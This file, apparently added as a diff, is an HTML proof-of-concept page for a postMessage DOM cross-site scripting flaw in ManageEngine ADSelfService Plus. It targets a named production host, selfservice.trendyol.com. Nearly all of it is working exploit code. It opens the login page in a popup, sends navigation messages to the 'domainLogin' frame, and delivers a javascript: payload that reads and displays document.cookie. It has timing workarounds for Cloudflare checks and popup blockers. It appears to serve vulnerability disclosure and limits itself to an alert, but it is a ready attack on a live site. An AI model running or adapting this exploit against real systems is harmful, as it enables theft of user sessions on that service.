@@ -1,0 +1,119 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>ADSSP postMessage DOM XSS — alert PoC</title>
+<style>
+  body{font:15px/1.45 system-ui,sans-serif;max-width:900px;margin:30px auto;padding:0 16px}
+  code,pre{font-family:ui-monospace,monospace}
+  #run{font-size:18px;padding:12px 22px;cursor:pointer}
+  pre{background:#111;color:#0f0;padding:14px;border-radius:8px;min-height:140px;white-space:pre-wrap}
+  .muted{color:#666}
+</style>
+</head>
+<body>
+<h1>ADSSP postMessage DOM XSS — alert PoC</h1>
+<p>Target: <code>https://selfservice.trendyol.com</code> (ManageEngine ADSelfService Plus).</p>
+<p class="muted">One click. The page opens the real login page in a popup and drives the
+vulnerable message listener. No credentials are needed and nothing on the server is modified.
+The popup should show a single <code>alert()</code> containing
+<code>document.domain</code> and <code>document.cookie</code>.</p>
+
+<button id="run">Run PoC (opens one popup)</button>
+<pre id="log">idle.</pre>
+
+<script>
+const SHOW = 'https://selfservice.trendyol.com/showLogin.cc';
+const SPA  = 'https://selfservice.trendyol.com/accounts/authVerify?operation=reset&isGina=false';
+
+const log = (...a) => { document.getElementById('log').textContent += a.join(' ') + '\n'; };
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+function send(win, requestName, params) {
+  win.postMessage(JSON.stringify({ requestName: requestName, params: JSON.stringify(params) }), '*');
+}
+
+async function reachable(url) {
+  try {
+    const c = new AbortController();
+    const t = setTimeout(() => c.abort(), 5000);
+    await fetch(url, { mode: 'no-cors', cache: 'no-store', signal: c.signal });
+    clearTimeout(t);
+    return true;
+  } catch (e) { return false; }
+}
+
+let currentRun = 0;
+
+document.getElementById('run').onclick = async () => {
+  const runId = ++currentRun;   // stop any previous loop so logs/popups do not mix
+  document.getElementById('log').textContent = '';
+  log('[*] Run clicked at ' + new Date().toLocaleTimeString());
+  if (location.protocol === 'file:') {
+    log('[!] This page is open as file:// — popups/postMessage are unreliable from file://.');
+    log('    Serve it over http(s) for a reliable reproduction.');
+  }
+  log('[i] Tested in Chrome/Chromium. Other browsers may handle the form javascript: action differently.');
+
+  // Unique name + unique alert token: repeated runs in the same browser tab
+  // must not be suppressed by sessionStorage left over from an earlier run.
+  const winName = 'adssp_alert_' + Date.now();
+  const token   = 'poc_' + Date.now().toString(36) + '_' + Math.random().toString(36).slice(2, 8);
+
+  // Open the popup FIRST, synchronously inside the click, so Chrome's user-activation
+  // window cannot expire while we wait on the network (Cloudflare can be slow).
+  const w = window.open(SHOW, winName);
+  if (!w) { log('[-] Popup blocked. Allow popups for this page, then click again.'); return; }
+  try { w.focus(); } catch (e) {}
+  log('[+] opened ' + SHOW + ' as ' + winName);
+
+  // showLogin.cc embeds the same-origin iframe NAMED "domainLogin" (/authorization.do).
+  // Do NOT just wait for "any iframe": a Cloudflare challenge page also contains one
+  // (Turnstile), which made the old version start its 10s navigation phase too early.
+  // Named child frames are readable cross-origin; a missing name throws, so try/catch.
+  const loginFrame = () => { try { return w.frames['domainLogin'] || null; } catch (e) { return null; } };
+  let sawOtherFrame = false;
+  for (let i = 0; i < 240 && !loginFrame(); i++) {   // up to 60s (Cloudflare check can take a while)
+    if (w.closed) { log('[-] Popup was closed.'); return; }
+    if (!sawOtherFrame && w.frames.length > 0) {
+      sawOtherFrame = true;
+      log('[.] popup has an iframe that is not the login frame (probably a Cloudflare check) — waiting for the real login page...');
+    }
+    if (i > 0 && i % 20 === 0) log('[.] waiting for the login page in the popup... ' + (i / 4) + 's');
+    await sleep(250);
+  }
+  if (!loginFrame()) { log('[-] The "domainLogin" iframe did not appear in 60s. Look at the popup: a Cloudflare block/challenge page means this browser/IP is blocked by the target.'); return; }
+  const child = () => loginFrame();
+  log('[+] login iframe "domainLogin" found; starting navigation + payload attempts');
+
+  // Only alert(document.domain) and document.cookie. The token makes the alert
+  // fire exactly once per run even if the SPA is reloaded or the message is
+  // delivered repeatedly while the dialog is open.
+  const xss =
+    "javascript:void(sessionStorage.getItem('" + token + "')||" +
+    "(sessionStorage.setItem('" + token + "','1')," +
+    "top.alert('document.domain: '+document.domain+'\\n\\ndocument.cookie: '+document.cookie)))//";
+
+  // Phase 1 (0-10s): send the navigation message repeatedly (it is ignored
+  // until /authorization.do's listener is registered) AND send the payload, so
+  // the alert fires as soon as the framed SPA has loaded AppsPane.js and
+  // FormFields.js. Phase 2 (10-90s): payload only; no further navigation, so
+  // the SPA is not reloaded after the alert.
+  for (let i = 0; i < 90; i++) {
+    if (runId !== currentRun) return;  // a newer run started
+    try {
+      if (i < 15) {
+        send(child(), 'JumpToLoadURL', [null, SPA, 'p', '_self', 'false', 'false', 'true']);
+      }
+      send(child(), 'removeAppPane', [xss]);
+    } catch (e) { /* frame may be navigating; next iteration retries */ }
+    if (i === 0) log('[+] payload is being sent; waiting for the SPA to load...');
+    if (i === 15) log('[+] navigation phase finished; payload continues');
+    if (i === 60) log('[+] still trying (the target may be slow)...');
+    await sleep(1000);
+  }
+  log('[+] done. If no alert appeared: check that the popup opened at all, that this page is served over http(s), and that the target is reachable from your network.');
+};
+</script>
+</body>
+</html>
